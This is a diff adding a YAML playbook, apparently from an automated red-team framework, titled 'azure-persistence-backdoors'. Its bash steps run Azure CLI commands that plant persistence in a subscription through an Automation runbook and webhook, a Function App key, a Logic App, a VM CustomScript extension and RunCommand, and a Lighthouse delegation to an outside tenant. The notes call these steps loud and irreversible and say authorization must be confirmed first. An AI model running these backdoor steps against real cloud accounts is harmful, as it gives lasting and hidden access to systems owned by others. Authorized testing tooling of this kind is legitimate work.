@@ -1,0 +1,94 @@
+id: azure-persistence-backdoors
+match:
+  asset_type:
+    - service
+  prior_state:
+    - target-authorization-confirmed
+    - cloud-provider
+vars:
+  - azure_subscription
+  - azure_rg
+  - azure_automation_account
+  - azure_runbook
+  - azure_function_app
+  - azure_vm
+  - azure_logic_app
+  - azure_lighthouse_tenant
+  - azure_principal_id
+notes: "Plants persistence in the authorized subscription: an Automation runbook plus webhook ({azure_runbook}), a Function App function key and Logic App workflow ({azure_function_app}, {azure_logic_app}), a VM extension/RunCommand on {azure_vm}, and a Lighthouse delegation to tenant {azure_lighthouse_tenant}. N4-5: loud and irreversible. Reports created/denied only and never prints a key or token. No LLM calls."
+noise: 4
+entry: low-priv-creds
+produces:
+  - persistence
+reversible: false
+preconditions:
+  - valid-credential
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        if az automation runbook create --automation-account-name {azure_automation_account} --resource-group {azure_rg} --name {azure_runbook} --type PowerShell --runbook-type PowerShell -o none >/dev/null 2>&1; then
+          echo "automation_runbook=created name={azure_runbook}"
+        else
+          echo "automation_runbook=denied name={azure_runbook}"
+        fi
+        if az automation webhook create --automation-account-name {azure_automation_account} --resource-group {azure_rg} --runbook-name {azure_runbook} --name forge-hook --uri "https://example.invalid/forge-hook" -o none >/dev/null 2>&1; then
+          echo "automation_webhook=created"
+        else
+          echo "automation_webhook=denied"
+        fi
+    needs_llm: false
+    timeout_seconds: 90
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        if az functionapp keys set --name {azure_function_app} --resource-group {azure_rg} --key-name forge-ops --key-type function -o none >/dev/null 2>&1; then
+          echo "function_key=created app={azure_function_app}"
+        else
+          echo "function_key=denied app={azure_function_app}"
+        fi
+        if az logic workflow create --resource-group {azure_rg} --name {azure_logic_app} --location westus2 --definition '{}' -o none >/dev/null 2>&1; then
+          echo "logic_app=created name={azure_logic_app}"
+        else
+          echo "logic_app=denied name={azure_logic_app}"
+        fi
+    needs_llm: false
+    timeout_seconds: 90
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        if az vm extension set --resource-group {azure_rg} --vm-name {azure_vm} --publisher Microsoft.Compute --name CustomScript --settings '{"commandToExecute":"id"}' -o none >/dev/null 2>&1; then
+          echo "vm_extension=created vm={azure_vm}"
+        else
+          echo "vm_extension=denied vm={azure_vm}"
+        fi
+        if az vm run-command invoke --resource-group {azure_rg} --name {azure_vm} --command-id RunShellScript --scripts "id" -o none >/dev/null 2>&1; then
+          echo "vm_run_command=invoked vm={azure_vm}"
+        else
+          echo "vm_run_command=denied vm={azure_vm}"
+        fi
+    needs_llm: false
+    timeout_seconds: 120
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        if az managedservices assignment create --definition "/subscriptions/{azure_subscription}/providers/Microsoft.ManagedServices/registrationDefinitions/forge-delegation" --resource-group {azure_rg} -o none >/dev/null 2>&1; then
+          echo "lighthouse_delegation=created tenant={azure_lighthouse_tenant}"
+        else
+          echo "lighthouse_delegation=denied tenant={azure_lighthouse_tenant}"
+        fi
+        echo "lighthouse_principal={azure_principal_id}"
+    needs_llm: false
+    timeout_seconds: 90
+    continue_on_error: true
